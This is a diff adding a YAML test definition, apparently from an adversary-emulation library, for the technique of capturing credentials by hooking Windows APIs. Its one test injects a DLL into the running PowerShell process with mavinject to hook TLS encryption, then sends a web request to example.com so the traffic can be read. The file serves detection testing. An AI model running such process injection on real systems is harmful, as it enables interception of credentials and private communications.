@@ -1,0 +1,21 @@
+technique_id: T1056.004
+name: 'Input Capture: Credential API Hooking'
+platform: windows
+tests:
+- name: Hook PowerShell TLS Encrypt/Decrypt Messages
+  description: Hooks functions in PowerShell to read TLS Communications
+  command: 'mavinject $pid /INJECTRUNNING "#{file_name}"
+
+    Invoke-WebRequest #{server_name} -UseBasicParsing
+
+    '
+  cleanup: ''
+  input_arguments:
+    file_name:
+      description: Dll To Inject
+      type: path
+      default: PathToAtomicsFolder\T1056.004\bin\T1056.004x64.dll
+    server_name:
+      description: TLS Server To Test Get Request
+      type: url
+      default: https://www.example.com
